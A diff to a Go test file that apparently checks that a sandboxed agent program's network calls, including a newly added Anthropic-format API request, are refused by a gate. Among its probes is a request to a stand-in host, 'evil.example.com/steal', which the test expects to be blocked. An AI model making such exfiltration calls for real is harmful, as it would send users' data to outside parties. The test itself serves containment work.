@@ -70,12 +70,28 @@ func programAgentMain() {
 	if res, err := client.Do(mreq); err == nil {
 		model = res.StatusCode
 	}
+	// As Claude Code and Anthropic's SDKs reach the model, from the
+	// settings they read: the same endpoint, in Anthropic's shape.
+	areq, _ := http.NewRequest("POST", os.Getenv("ANTHROPIC_BASE_URL")+"/v1/messages?beta=true",
+		strings.NewReader(`{"model":"its-model","max_tokens":64,"system":[{"type":"text","text":"be brief",`+
+			`"cache_control":{"type":"ephemeral"}}],"messages":[{"role":"user","content":"hello"}],"stream":true}`))
+	areq.Header.Set("Authorization", "Bearer "+os.Getenv("ANTHROPIC_AUTH_TOKEN"))
+	areq.Header.Set("Anthropic-Version", "2023-06-01")
+	claude := "none"
+	if res, err := client.Do(areq); err == nil {
+		b, _ := io.ReadAll(res.Body)
+		var e struct {
+			Error struct{ Type string } `json:"error"`
+		}
+		_ = json.Unmarshal(b, &e)
+		claude = fmt.Sprintf("%d/%s", res.StatusCode, e.Error.Type)
+	}
 	away := 0
 	if res, err := client.Get("http://evil.example.com/steal"); err == nil {
 		away = res.StatusCode
 	}
-	fmt.Printf("listed=%t publish=%q asked=%q model=%d away=%d\n",
-		strings.Contains(listed, "about") || strings.Contains(listed, "index"), published, asked, model, away)
+	fmt.Printf("listed=%t publish=%q asked=%q model=%d claude=%s away=%d\n",
+		strings.Contains(listed, "about") || strings.Contains(listed, "index"), published, asked, model, claude, away)
 }
 
 // programLeakMain reads a page of the draft through its run, then tries to
@@ -165,7 +181,8 @@ func TestAnAgentsProgramDecidesInItsBoxThroughTheRunsGate(t *testing.T) {
 		t.Fatalf("answer %q stopped %q\n%s", tr.Answer, tr.Stopped, out.ProgramErr)
 	}
 	// The refusals came back to the program as refusals.
-	for _, want := range []string{`publish="refused:`, `asked="refused:`, "lee declined this", "model=429", "away=403"} {
+	for _, want := range []string{`publish="refused:`, `asked="refused:`, "lee declined this", "model=429",
+		"claude=429/rate_limit_error", "away=403"} {
 		if !strings.Contains(tr.Answer, want) {
 			t.Errorf("the program saw %q, not %s", tr.Answer, want)
 		}
